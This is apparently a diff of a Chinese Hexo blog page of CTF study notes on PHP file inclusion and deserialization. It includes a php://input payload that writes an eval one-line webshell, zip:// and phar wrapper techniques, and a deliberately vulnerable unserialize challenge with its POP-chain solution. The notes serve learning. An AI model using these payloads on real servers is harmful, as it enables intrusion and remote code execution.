@@ -133,7 +133,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/30/%E5%AF%B9%E4%BA%8ESQL%E6%B3%A8%E5%85%A5%E4%B8%AD%E7%9A%84%E5%B8%B8%E8%A7%81%E8%AF%AD%E5%8F%A5/" data-id="cmya6v0ft00104wthci9134py" data-title="对于SQL注入中的常见语句" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/30/%E5%AF%B9%E4%BA%8ESQL%E6%B3%A8%E5%85%A5%E4%B8%AD%E7%9A%84%E5%B8%B8%E8%A7%81%E8%AF%AD%E5%8F%A5/" data-id="cmyegq9mv000ybsthajiwdjqo" data-title="对于SQL注入中的常见语句" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -208,7 +208,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/28/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E9%A2%98%E7%9B%AE/" data-id="cmya6v0fu00144wthfysp3w4o" data-title="文件包含题目" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/28/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E9%A2%98%E7%9B%AE/" data-id="cmyegq9mw0013bsthdhyv1vj3" data-title="文件包含题目" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -257,9 +257,10 @@
 <p>(先看php_filter.php，再看flag.php),将得到的进行base64解码就得到了flag（flag在flag.php中）</p>
 <h1 id="3-通过php-input过滤获取webshell"><a href="#3-通过php-input过滤获取webshell" class="headerlink" title="3.通过php_input过滤获取webshell"></a>3.通过php_input过滤获取webshell</h1><p><strong>原理</strong>：将POST中的代码当成临时文件，读取文件</p>
 <p><strong>形式</strong>：?file&#x3D;php:&#x2F;&#x2F;input(这是在get中进行的)而在POST中加上一句话木马的文件：<code>&lt;?php fputs(fopen(&quot;shell.php&quot;,&quot;w&quot;),&#39;&lt;?php eval($_POST[passwd]);?&gt;&#39;)?&gt;</code></p>
-<p><strong>注意</strong>：上面的一长串是不能缩短为只有一句话木马，因为在php_input和include中只是一次请求，不是持久文件，而蚁剑是需要长时间的连接，所以就一定要将一句话木马保存在文件中，之后再进行访问shell.php，使服务器读取一句话木马即可</p>
+<p><strong>注意</strong>：上面的一长串是不能缩短为只有一句话木马，因为在php_input和include中只是一次请求，不是持久文件，而蚁剑是需要长时间的连接，所以就一定要将一句话木马保存在文件中，之后再进行访问shell.php（直接访问路径，在后面加导航shell.php），使服务器读取一句话木马即可</p>
 <h1 id="4-通过php解压缩过滤获取webshell"><a href="#4-通过php解压缩过滤获取webshell" class="headerlink" title="4.通过php解压缩过滤获取webshell"></a>4.通过php解压缩过滤获取webshell</h1><p><strong>原理</strong>：通过上传压缩文件，躲避系统对后缀的过滤，在通过**zip:&#x2F;&#x2F;****phar:&#x2F;&#x2F;****bzip2:&#x2F;&#x2F;****zlib:&#x2F;&#x2F;**这样的伪协议<u>解压文件</u>，进行读取</p>
 <p><strong>形式</strong>：?file&#x3D;zip:&#x2F;&#x2F;(加上绝对路径)%23(加上要看的webshell)</p>
+<p>eg:?file&#x3D;zip:&#x2F;&#x2F;&#x2F;绝对路径&#x2F;shell.zip%23shell.php</p>
 <p><strong>注意</strong>：使用%23（#）如果写#后面会被服务器当成注释。</p>
 <p><strong>步骤</strong>：先上传zip的文件，复制其地址，再在get中写上面的形式，即可</p>
 <h1 id="5-通过php-data协议绕过获取webhell"><a href="#5-通过php-data协议绕过获取webhell" class="headerlink" title="5.通过php_data协议绕过获取webhell"></a>5.通过php_data协议绕过获取webhell</h1><p><strong>原理</strong>：和php_input基本相同，只是直接在get后面加上一句话木马和创造永久文件</p>
@@ -272,7 +273,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/27/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E7%9A%84%E4%BC%AA%E4%BB%A3%E7%A0%81%E4%BD%BF%E7%94%A8/" data-id="cmya6v0fu00134wth7iri9oc2" data-title="文件包含的伪代码使用" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/27/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E7%9A%84%E4%BC%AA%E4%BB%A3%E7%A0%81%E4%BD%BF%E7%94%A8/" data-id="cmyegq9mw0014bsthbov3hsr3" data-title="文件包含的伪代码使用" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -369,7 +370,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/27/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%E7%AE%80%E5%8D%95%E4%BB%8B%E7%BB%8D%E5%8A%A0%E7%AE%80%E5%8D%95%E7%BB%95%E8%BF%87/" data-id="cmya6v0ft00124wthfqm33o9p" data-title="文件包含漏洞简单介绍加简单绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/27/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%E7%AE%80%E5%8D%95%E4%BB%8B%E7%BB%8D%E5%8A%A0%E7%AE%80%E5%8D%95%E7%BB%95%E8%BF%87/" data-id="cmyegq9mw0012bsthhyej562t" data-title="文件包含漏洞简单介绍加简单绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -463,11 +464,22 @@
 <p>是看this中（就是cookie中的）isVip的值是true 就继续下面的。</p>
 <p>所以这题中，get中username&#x3D;admin，passwd&#x3D;123,</p>
 <p>在cookie中是username&#x3D;admin，passwd&#x3D;123,isvip&#x3D;true即可</p>
+<h1 id="三-新芽社团招新系统"><a href="#三-新芽社团招新系统" class="headerlink" title="三.新芽社团招新系统"></a>三.新芽社团招新系统</h1><h2 id="1-代码"><a href="#1-代码" class="headerlink" title="1.代码"></a>1.代码</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br></pre></td><td class="code"><pre><span class="line">&lt;?php</span><br><span class="line">/**</span><br><span class="line"> * 新芽社团招新系统 v0.1</span><br><span class="line"> *</span><br><span class="line"> * 入口：GET application = base64(serialize(Application))</span><br><span class="line"> * 目标：读取 /flag</span><br><span class="line"> */</span><br><span class="line">error_reporting(E_ALL);</span><br><span class="line">ini_set(&#x27;display_errors&#x27;, &#x27;0&#x27;);</span><br><span class="line"></span><br><span class="line">class Application</span><br><span class="line">&#123;</span><br><span class="line">    public $role = &#x27;freshman&#x27;;</span><br><span class="line">    public $material;</span><br><span class="line"></span><br><span class="line">    public function __construct()</span><br><span class="line">    &#123;</span><br><span class="line">        // 新提交的报名表默认是普通新生。</span><br><span class="line">        $this-&gt;role = &#x27;freshman&#x27;;</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    public function __wakeup()</span><br><span class="line">    &#123;</span><br><span class="line">        // 恢复报名表时重新核对身份，普通新生不能保留附加材料。</span><br><span class="line">        if ($this-&gt;role !== &#x27;admin&#x27;) &#123;</span><br><span class="line">            $this-&gt;material = null;</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    public function __destruct()</span><br><span class="line">    &#123;</span><br><span class="line">        // 管理员报名表会在请求结束时打印材料。</span><br><span class="line">        if ($this-&gt;role === &#x27;admin&#x27;) &#123;</span><br><span class="line">            echo $this-&gt;material;</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line">class Attachment</span><br><span class="line">&#123;</span><br><span class="line">    public $path;</span><br><span class="line"></span><br><span class="line">    public function __toString()</span><br><span class="line">    &#123;</span><br><span class="line">        // 附件出现在字符串上下文时，读取它的内容。</span><br><span class="line">        return (string)@file_get_contents($this-&gt;path);</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line">$raw = $_GET[&#x27;application&#x27;] ?? &#x27;&#x27;;</span><br><span class="line"></span><br><span class="line">if ($raw === &#x27;&#x27;) &#123;</span><br><span class="line">    header(&#x27;Content-Type: text/html; charset=utf-8&#x27;);</span><br><span class="line">    echo &#x27;&lt;!doctype html&gt;&lt;meta charset=&quot;utf-8&quot;&gt;&lt;title&gt;新芽社团招新系统&lt;/title&gt;&#x27;;</span><br><span class="line">    echo &#x27;&lt;h1&gt;新芽社团招新系统&lt;/h1&gt;&#x27;;</span><br><span class="line">    echo &#x27;&lt;p&gt;招新系统 v0.1 · 源码如下&lt;/p&gt;&#x27;;</span><br><span class="line">    highlight_file(__FILE__);</span><br><span class="line">    exit;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line">// 兼容浏览器把 Base64 中的 “+” 解析成空格的情况。</span><br><span class="line">$decoded = base64_decode(str_replace(&#x27; &#x27;, &#x27;+&#x27;, $raw));</span><br><span class="line">$app = @unserialize($decoded);</span><br><span class="line"></span><br><span class="line">if (!($app instanceof Application)) &#123;</span><br><span class="line">    exit(&quot;invalid application\n&quot;);</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line">echo &quot;application received\n&quot;;</span><br></pre></td></tr></table></figure>
+
+<h2 id="2-讲解"><a href="#2-讲解" class="headerlink" title="2.讲解"></a>2.讲解</h2><p>这是deepseek参考第二题写的题目，我感觉还是不错的。</p>
+<p>目标是通过&#x2F;flag看flag，就先看有没有危险代码，来构造pop链</p>
+<h5 id="·发现了file-get-contents这是读取文件，再返回内容。"><a href="#·发现了file-get-contents这是读取文件，再返回内容。" class="headerlink" title="·发现了file_get_contents这是读取文件，再返回内容。"></a><strong>·</strong>发现了file_get_contents这是读取文件，再返回内容。</h5><p>开始反推pop链，__toString()  __destruct() 这时候来思考__destruct() 的触发时机，是到最后才执行，所以前面看看还有没限制，发现weakup是role必须是admin，不然会将$material的值删掉。所以role必须赋值为admin</p>
+<p><img src="https://toast145145.github.io/images/image-20270102175013612.png" alt="image-20270102175013612"></p>
+<h2 id="3-构造pop链"><a href="#3-构造pop链" class="headerlink" title="3.构造pop链"></a>3.构造pop链</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">&#125;</span><br><span class="line">$Attachment = new Attachment();</span><br><span class="line">$Attachment-&gt;path = &#x27;/flag&#x27;;</span><br><span class="line">$Application = new Application();</span><br><span class="line">$Application-&gt;role = &#x27;admin&#x27;;</span><br><span class="line">$Application-&gt;material = $Attachment;</span><br><span class="line">echo serialize($Application);</span><br></pre></td></tr></table></figure>
+
+<h2 id="4-看后面对GET传参的改变"><a href="#4-看后面对GET传参的改变" class="headerlink" title="4.看后面对GET传参的改变"></a>4.看后面对GET传参的改变</h2><p>是将空格改为+，避免base64的编码错误。再进行反序列化。</p>
+<p>考虑到反序列化的是base64语言，所以事先先把pop链生成的代码base64解码一下，这样到反序列化时就可以成功执行了。</p>
+<h1 id="——————————感悟——————————"><a href="#——————————感悟——————————" class="headerlink" title="——————————感悟——————————"></a>——————————感悟——————————</h1><p>就是一般是构造pop链时，反推链时，一般最后面是_destruct()就是题目里面的是最后会将对象销毁，所以会使用_destruct()，所以pop链创造的是条件，在反序列化后触发_destruct()就会将pop链中的东西执行出来。</p>
 
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/25/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84%E9%A2%98%E7%9B%AE/" data-id="cmya6v0fs000s4wth7vnp9bcx" data-title="php反序列化的题目" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/25/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84%E9%A2%98%E7%9B%AE/" data-id="cmyegq9mt000qbsth0jwpaa7x" data-title="php反序列化的题目" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -504,10 +516,12 @@
         <h1 id="一-phar反序列化漏洞讲解"><a href="#一-phar反序列化漏洞讲解" class="headerlink" title="一.phar反序列化漏洞讲解"></a>一.phar反序列化漏洞讲解</h1><h2 id="1-原理"><a href="#1-原理" class="headerlink" title="1.原理"></a>1.原理</h2><p>phar是打包文件，是将所有可执行的文件打包在phar</p>
 <p>系统在使用phar的文件时，遇到序列化的就反序列化进行解析文件。（（关键的时反序列化，这时就可以触发一些魔术方法。</p>
 <p>phar文件不吃后缀，就是只要可以上传成功就可以以phar来操作</p>
+<p>条件是有文件操作函数，如下：</p>
+<p><img src="https://toast145145.github.io/images/image-20270102150258774.png" alt="image-20270102150258774"></p>
 <h2 id="2-前提"><a href="#2-前提" class="headerlink" title="2.前提"></a>2.前提</h2><p>1.phar文件能上传到服务器</p>
 <p>2.代码中有相应的魔术方法（渗入点）</p>
 <p>3.代码中存在文件操作函数（就是调用文件的内容）</p>
-<p>4.文件操作函数参数可控（就是可以调用）</p>
+<p>4.文件操作函数参数可控（就是可以调用，且：&#x2F;phar等没有被过滤）</p>
 <h2 id="3-例题"><a href="#3-例题" class="headerlink" title="3.例题"></a>3.例题</h2><figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="title function_ invoke__">highlight_file</span>(<span class="keyword">__FILE__</span>);</span><br><span class="line"><span class="title function_ invoke__">error_reporting</span>(<span class="number">0</span>);</span><br><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">TestObject</span> </span>&#123;</span><br><span class="line">  <span class="keyword">public</span> <span class="function"><span class="keyword">function</span> <span class="title">__destruct</span>(<span class="params"></span>) </span>&#123;</span><br><span class="line">    <span class="keyword">include</span>(<span class="string">&#x27;flag.php&#x27;</span>);</span><br><span class="line">    <span class="keyword">echo</span> <span class="variable">$flag</span>;</span><br><span class="line">  &#125;</span><br><span class="line">&#125;</span><br><span class="line"><span class="variable">$filename</span> = <span class="variable">$_POST</span>[<span class="string">&#x27;file&#x27;</span>];</span><br><span class="line"><span class="keyword">if</span> (<span class="keyword">isset</span>(<span class="variable">$filename</span>))&#123;</span><br><span class="line">  <span class="keyword">echo</span> <span class="title function_ invoke__">md5_file</span>(<span class="variable">$filename</span>);</span><br><span class="line">&#125;</span><br><span class="line"><span class="comment">//upload.php</span></span><br><span class="line"><span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
 
 <p>目标  echo $flag;</p>
@@ -524,7 +538,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/24/phar%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%BC%8F%E6%B4%9E%E8%AE%B2%E8%A7%A3/" data-id="cmya6v0fr000m4wthhz770c1k" data-title="phar反序列化漏洞讲解" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/24/phar%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%BC%8F%E6%B4%9E%E8%AE%B2%E8%A7%A3/" data-id="cmyegq9mr000mbsthhfec6dr4" data-title="phar反序列化漏洞讲解" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -568,7 +582,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/24/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84%E5%BC%95%E7%94%A8%E7%BB%95%E8%BF%87/" data-id="cmya6v0fs000r4wth20wm1m2c" data-title="php反序列化的引用绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/24/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84%E5%BC%95%E7%94%A8%E7%BB%95%E8%BF%87/" data-id="cmyegq9mu000sbsthbkzb9zh0" data-title="php反序列化的引用绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -614,7 +628,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/24/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84weakup%E9%AD%94%E6%9C%AF%E6%96%B9%E6%B3%95%E7%BB%95%E8%BF%87/" data-id="cmya6v0fr000o4wthf6em6sfo" data-title="php反序列化的weakup魔术方法绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/24/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84weakup%E9%AD%94%E6%9C%AF%E6%96%B9%E6%B3%95%E7%BB%95%E8%BF%87/" data-id="cmyegq9mt000obsthdwvw2fu8" data-title="php反序列化的weakup魔术方法绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -674,7 +688,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/23/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84%E5%AD%97%E7%AC%A6%E4%B8%B2%E9%80%83%E9%80%B8/" data-id="cmya6v0fr000q4wth6govfs79" data-title="php反序列化的字符串逃逸" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/23/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84%E5%AD%97%E7%AC%A6%E4%B8%B2%E9%80%83%E9%80%B8/" data-id="cmyegq9mt000pbsth7jj5e5z5" data-title="php反序列化的字符串逃逸" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -772,12 +786,29 @@
 <p>返回值：把参数赋值给不存在的成员属性的名称</p>
 <h3 id="11-clone"><a href="#11-clone" class="headerlink" title="11._clone()"></a>11._clone()</h3><p>触发时机：当使用clone时（clone是将clone括号中的东西进行复制，然后这个过程触发了_clone()这个魔术方法）</p>
 <h3 id="12-tostring"><a href="#12-tostring" class="headerlink" title="12._tostring()"></a>12._tostring()</h3><p>触发时机：将对象以字符串来执行</p>
+<p>一般触发形式：1.字符串拼接：看到$str &#x3D; “结果是：” . $obj;这种后面是加字符串的，使用就会触发。</p>
+<p>​						   2.echo：看到echo，这个后面是不能输出对象的，所以将对象转换为字符串，从而触											发该方法。</p>
+<p>​						   3.strlen($obj)：strlen()是用来计算字符串的长度的，所以就会将放进去的对象改为字														  符串</p>
 <h3 id="13-invoke"><a href="#13-invoke" class="headerlink" title="13._invoke()"></a>13._invoke()</h3><p>触发时机：将对象当成函数来执行</p>
+<h4 id="14-debugInfo"><a href="#14-debugInfo" class="headerlink" title="14.__debugInfo()"></a><code>14.__debugInfo()</code></h4><ul>
+<li><strong>触发时机</strong>：<code>var_dump()</code> 打印对象时。</li>
+<li><strong>返回值</strong>：数组，决定打印哪些属性。</li>
+<li><strong>CTF 用途</strong>：可能用于隐藏敏感属性，也可能在调试输出时触发额外逻辑。</li>
+</ul>
+<h4 id="15-set-state-array"><a href="#15-set-state-array" class="headerlink" title="15.__set_state($array)"></a><code>15.__set_state($array)</code></h4><ul>
+<li><p><strong>触发时机</strong>：<code>var_export()</code> 导出对象时。</p>
+</li>
+<li><p><strong>参数</strong>：属性数组。</p>
+</li>
+<li><p><strong>返回值</strong>：对象。</p>
+<p>比较 __get， __call，__set</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">$obj-&gt;name = &#x27;星尘档案馆&#x27;;          // 触发 __set(赋值)</span><br><span class="line">var_dump($obj-&gt;name);             // 触发 __get(调用属性)</span><br><span class="line">var_dump($obj-&gt;missing);          // 触发 __get</span><br><span class="line">var_dump($obj-&gt;sum(1, 2, 3));     // 触发 __call(调用对象就是函数)</span><br></pre></td></tr></table></figure></li>
+</ul>
 
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/22/php%E7%9A%84%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/" data-id="cmya6v0fs000t4wthe0kt4474" data-title="php的反序列化" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/22/php%E7%9A%84%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/" data-id="cmyegq9mu000wbsthavxkhsmb" data-title="php的反序列化" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -871,7 +902,7 @@
   <div class="outer">
     <div id="footer-info" class="inner">
       
-      &copy; 2026 Toast145145<br>
+      &copy; 2027 Toast145145<br>
       Powered by <a href="https://hexo.io/" target="_blank">Hexo</a>
     </div>
   </div>
